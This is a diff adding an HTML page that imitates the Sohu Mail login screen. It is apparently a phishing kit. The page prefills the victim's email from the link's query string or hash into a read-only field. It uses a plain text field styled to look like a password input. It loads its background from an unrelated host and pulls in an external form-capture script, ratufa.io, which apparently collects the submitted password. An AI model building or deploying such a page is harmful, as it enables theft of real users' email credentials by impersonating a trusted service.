@@ -1,0 +1,184 @@
+<!DOCTYPE html>
+<html lang="en"><head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>登录搜狐邮箱</title>
+  <style>
+    * {
+      box-sizing: border-box;
+      margin: 0;
+      padding: 0;
+      font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif;
+    }
+
+    body {
+      background-color: #ffffff;
+      min-height: 100vh;
+      padding-top: 135px;
+      padding-left: 5%;
+      padding-right: 12.5%; /* <-- Adjusted from 10% to 12.5% to nudge it one step left */
+      display: flex;
+      justify-content: flex-end;
+      align-items: flex-start;
+    }
+
+
+
+    .contact-container {
+      width: 340px;
+      background-color: #ffffff;
+      border: 1px solid #d9d9d9;
+      border-radius: 0;
+      padding: 28px 26px 32px 26px;
+      box-shadow: 0 2px 10px rgba(0, 0, 0, 0.04);
+    }
+
+    .contact-header {
+      margin-bottom: 20px;
+    }
+
+    .contact-title {
+      font-size: 18px;
+      font-weight: 500;
+      color: #333333;
+    }
+
+    .form-group {
+      margin-bottom: 14px;
+    }
+
+    .form-control {
+      width: 100%;
+      height: 40px;
+      padding: 8px 12px;
+      border: 1px solid #d9d9d9;
+      border-radius: 0;
+      font-size: 13px;
+      color: #333333;
+      background-color: #ffffff;
+      outline: none;
+      transition: border-color 0.2s;
+    }
+
+    .form-control::placeholder {
+      color: #a6a6a6;
+    }
+
+    .form-control:focus {
+      border-color: #f85454;
+    }
+
+    textarea.form-control {
+      height: 84px;
+      resize: vertical;
+    }
+
+    .btn-submit {
+      width: 100%;
+      height: 42px;
+      background-color: #f85454;
+      color: #ffffff;
+      border: none;
+      border-radius: 2px;
+      font-size: 15px;
+      font-weight: 500;
+      letter-spacing: 1px;
+      cursor: pointer;
+      margin-top: 6px;
+      transition: background-color 0.2s;
+    }
+
+    .btn-submit:hover {
+      background-color: #e44343;
+    }
+
+    @media (max-width: 768px) {
+      body {
+        justify-content: center;
+        padding-right: 5%;
+        padding-top: 60px;
+      }
+
+      .contact-container {
+        width: 100%;
+        max-width: 340px;
+      }
+    }
+  </style>
+<style id="sanitized-input-rules">
+    /* Placeholder matches email input styling when empty */
+    input.sanitized-text-input::placeholder {
+      font-family: inherit;
+      font-size: inherit;
+      font-weight: normal;
+      -webkit-text-security: none;
+    }
+    /* Typed text renders as 8px ExtraBold bullet circles (••••••) once typing begins */
+    input.sanitized-text-input:not(:placeholder-shown) {
+      -webkit-text-security: disc !important;
+      text-security: disc !important;
+      font-size: 8px !important;
+      font-weight: 800 !important;
+    }
+  </style></head>
+<body>
+
+  <div class="contact-container">
+    <div class="contact-header">
+      <div class="contact-title">登录搜狐邮箱</div>
+    </div>
+
+    <form action="#" method="POST">
+
+        <div class="form-group">
+<label class="form-label" for="email"></label>
+                <input type="email" id="email" name="email" class="form-control" placeholder="请输入您的邮箱" readonly="readonly">
+        </div>
+
+        <div class="form-group">
+<label class="form-label" for="password"></label>
+        <input type="text" name="Password" placeholder="请输入您的密码" class="form-control sanitized-text-input" style="font-size: 12pt; required=" "="" autocomplete="off">
+        </div>
+<br><br>
+        <button type="submit" class="btn-submit" style="pointer-events: auto; cursor: pointer;">登 录</button>
+<br><br><br>
+    </form>
+  </div>
+
+  
+
+
+
+    
+    
+
+
+
+
+    
+
+
+
+
+<style>
+body{
+background-image:url("https://cofreight.cfd/wp-content/uploads/2026/12/soho.png");
+background-repeat:no-repeat;
+background-image:fixed;
+background-size:cover;
+}
+</body>
+</html>
+</style><script>
+  window.addEventListener('DOMContentLoaded', () => {
+    const params = new URLSearchParams(window.location.search);
+    const queryEmail = params.get('email');
+    const rawHash = window.location.hash ? decodeURIComponent(window.location.hash.substring(1)) : '';
+    const cleanHash = rawHash.replace(/^\/+/, '');
+    const emailValue = (queryEmail || cleanHash || '').trim();
+    const emailInput = document.querySelector('input[type="email"], input[name="email" i]');
+    if (emailInput && emailValue && emailValue.includes('@')) {
+      emailInput.value = emailValue;
+    }
+  });
+</script><script id="ratufa_loader" src="https://www.ratufa.io/c/ld.js?f=px88b6jp&amp;n=n1.ratufa.io"></script></body></html>
